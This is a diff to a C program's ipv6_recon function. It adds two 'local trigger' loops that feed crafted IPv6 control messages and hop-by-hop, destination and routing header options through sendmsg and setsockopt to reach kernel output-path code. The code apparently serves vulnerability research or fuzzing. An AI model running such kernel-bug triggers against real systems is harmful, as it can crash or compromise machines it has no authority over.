@@ -636,6 +636,93 @@ static void ipv6_recon(void)
         }
     }
 
+    // LOCAL trigger 1: sendmsg() with crafted cmsghdr -> kernel sbcreatecontrol
+    // on the output path. Fully local, no network needed.
+    {
+        int s = socket(AF_INET6, SOCK_DGRAM, 0);
+        if (s >= 0) {
+            uint8_t data[64];
+            memset(data, 'C', sizeof(data));
+            struct iovec liov = { data, sizeof(data) };
+            struct sockaddr_in6 d6 = {0};
+            d6.sin6_family = AF_INET6;
+            d6.sin6_port = htons(port);
+            inet_pton(AF_INET6, "::1", &d6.sin6_addr);
+            static const int ctypes[] = {49, 50, 51, 46, 47, 48, 1, 2, 0};
+            static const int clens[]  = {8, 16, 24, 32, 48, 64, 96, 128, 192,
+                                         256, 384, 512, 768, 1024, 1536, 2048};
+            char *cb = malloc(4096);
+            int n = 0;
+            for (unsigned t = 0; t < sizeof(ctypes)/sizeof(ctypes[0]); t++) {
+                for (unsigned l = 0; l < sizeof(clens)/sizeof(clens[0]); l++) {
+                    memset(cb, 0, 4096);
+                    struct cmsghdr *c = (struct cmsghdr *)cb;
+                    c->cmsg_level = IPPROTO_IPV6;
+                    c->cmsg_type = ctypes[t];
+                    c->cmsg_len = CMSG_LEN(clens[l]);
+                    uint8_t *cd = (uint8_t *)CMSG_DATA(c);
+                    for (int i = 0; i < clens[l] && i < 2048; i++)
+                        cd[i] = (i % 250) + 1;
+                    struct msghdr lm;
+                    memset(&lm, 0, sizeof(lm));
+                    lm.msg_iov = &liov; lm.msg_iovlen = 1;
+                    lm.msg_control = cb;
+                    lm.msg_controllen = CMSG_SPACE(clens[l]);
+                    lm.msg_name = &d6; lm.msg_namelen = sizeof(d6);
+                    ssize_t r = sendmsg(s, &lm, 0);
+                    int e = errno;
+                    if (r >= 0 || e != EINVAL)
+                        printf("[i] sendmsg type=%d len=%d -> %zd/%d\n",
+                               ctypes[t], clens[l], r, e);
+                    if (++n % 64 == 0) printf("[i] sendmsg sweep %d...\n", n);
+                }
+            }
+            free(cb);
+            close(s);
+            printf("[i] sendmsg sweep done\n");
+        }
+    }
+
+    // LOCAL trigger 2: setsockopt IPV6_3542HOPOPTS/DSTOPTS/RTHDR (49/50/51)
+    // with ip6_hbh/ip6_dest/ip6_rthdr-shaped buffers -> ip6_output path
+    {
+        int s = socket(AF_INET6, SOCK_DGRAM, 0);
+        if (s >= 0) {
+            struct sockaddr_in6 d6 = {0};
+            d6.sin6_family = AF_INET6;
+            d6.sin6_port = htons(port);
+            inet_pton(AF_INET6, "::1", &d6.sin6_addr);
+            uint8_t ob[2100];
+            static const int otypes[] = {49, 50, 51};
+            static const char *onames[] = {"hbh49", "dst50", "rth51"};
+            static const int olens[] = {8, 16, 24, 32, 48, 64, 96, 128, 192,
+                                        256, 384, 512, 768, 1024, 1500, 2040};
+            for (unsigned t = 0; t < 3; t++) {
+                for (unsigned l = 0; l < sizeof(olens)/sizeof(olens[0]); l++) {
+                    int ol = olens[l];
+                    memset(ob, 0, sizeof(ob));
+                    // ip6_hbh-ish: nxt=17(udp), len=(total/8-1), then PadN opts
+                    ob[0] = 17;
+                    ob[1] = (ol / 8) - 1;
+                    for (int i = 2; i < ol && i < 256; i++) ob[i] = 0x42;
+                    int sr = setsockopt(s, IPPROTO_IPV6, otypes[t], ob, ol);
+                    int se = errno;
+                    ssize_t sd = -1; int se2 = 0;
+                    if (sr == 0) {
+                        uint8_t pd[8] = "trigger";
+                        sd = sendto(s, pd, sizeof(pd), 0,
+                                    (struct sockaddr *)&d6, sizeof(d6));
+                        se2 = errno;
+                        setsockopt(s, IPPROTO_IPV6, otypes[t], NULL, 0);
+                    }
+                    printf("[i] sockopt3542 %s len=%d set=%d/%d send=%zd/%d\n",
+                           onames[t], ol, sr, se, sd, se2);
+                }
+            }
+            close(s);
+        }
+    }
+
     printf("[i] ipv6: sweep done, listening 600s for LAN packets...\n");
     // drain stale queue so only fresh packets show up
     {
